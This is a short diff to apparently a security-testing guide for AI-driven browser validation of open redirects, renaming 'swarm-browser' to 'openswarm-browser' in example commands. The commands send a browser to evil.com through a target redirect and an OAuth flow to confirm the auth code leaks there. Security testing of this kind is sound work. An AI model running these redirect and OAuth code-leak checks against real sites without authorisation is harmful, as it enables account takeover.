@@ -180,13 +180,13 @@ Before confirming exploitability, use the browser to validate in a real browser 
 
 ```bash
 # Verify browser follows redirect to attacker URL
-swarm-browser "Navigate to https://target.com/redirect?url=https://evil.com and confirm the browser lands on evil.com"
+openswarm-browser "Navigate to https://target.com/redirect?url=https://evil.com and confirm the browser lands on evil.com"
 
 # Check if redirect works in OAuth flow context
-swarm-browser "Start OAuth flow at https://target.com/oauth/authorize?redirect_uri=https://target.com/redirect?url=https://evil.com and verify the auth code is sent to evil.com"
+openswarm-browser "Start OAuth flow at https://target.com/oauth/authorize?redirect_uri=https://target.com/redirect?url=https://evil.com and verify the auth code is sent to evil.com"
 
 # Direct extraction (no API key needed)
-swarm-browser extract <url> "<js_expression>"
+openswarm-browser extract <url> "<js_expression>"
 ```
 
 Use direct `navigate`/`extract` commands when no AI agent is needed. Use the AI Agent (requires API key) for autonomous multi-step validation.
